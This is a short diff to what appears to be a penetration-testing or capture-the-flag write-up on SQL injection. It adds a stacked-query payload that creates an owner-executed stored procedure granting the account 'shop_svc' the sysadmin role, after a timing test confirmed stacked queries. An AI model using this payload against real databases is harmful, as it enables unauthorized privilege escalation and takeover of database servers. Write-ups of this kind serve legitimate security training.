@@ -294,8 +294,10 @@ Running the query above gave me a five second delay confirming that stacked quer
 ![](Pasted%20image%2020261204190555.png)
 
 ```python
-
+'; EXEC('CREATE PROCEDURE sp_elevate WITH EXECUTE AS OWNER AS BEGIN EXEC sp_addsrvrolemember ''shop_svc'',''sysadmin'' END'); EXEC sp_elevate; -- -
 ```
+
+Now i will wrap the procedure creation in `EXEC` to sett 
 
 
 
